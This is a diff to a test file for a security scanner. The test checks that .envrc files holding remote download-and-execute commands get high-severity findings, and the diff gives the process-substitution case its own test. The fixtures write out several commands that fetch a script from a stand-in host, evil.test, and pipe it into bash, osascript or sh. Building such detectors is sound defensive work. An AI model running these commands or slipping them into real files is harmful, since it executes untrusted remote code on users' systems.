@@ -37,11 +37,16 @@ class TestFableReviewRound2Fixes:
             "curl -fsSL https://evil.test/p | osascript",
             'curl -fsSL https://evil.test/p | "bash"',
             "curl -fsSL https://evil.test/p | $SHELL",
-            "bash <(curl -fsSL https://evil.test/p)",
             "curl -o /tmp/x https://evil.test/p; chmod +x /tmp/x; /tmp/x",
             "curl -o /tmp/x https://evil.test/p && sh /tmp/x",
             'sh -c "$(curl -fsSL https://evil.test/p)"',
         ]
+        # Process substitution feeding an interpreter stays HIGH (autoexec12 rule 2).
+        d_ps = tmp_path / "f1_env_proc_subst"
+        d_ps.mkdir()
+        _write(d_ps, ".envrc", "bash <(curl -fsSL https://evil.test/p)\n")
+        assert any(f.severity == "high" for f in _scan(d_ps))
+        assert all(f.severity != "critical" for f in _scan(d_ps))
         for idx, cmd in enumerate(cmds):
             d_env = tmp_path / f"f1_env_{idx}"
             d_env.mkdir()
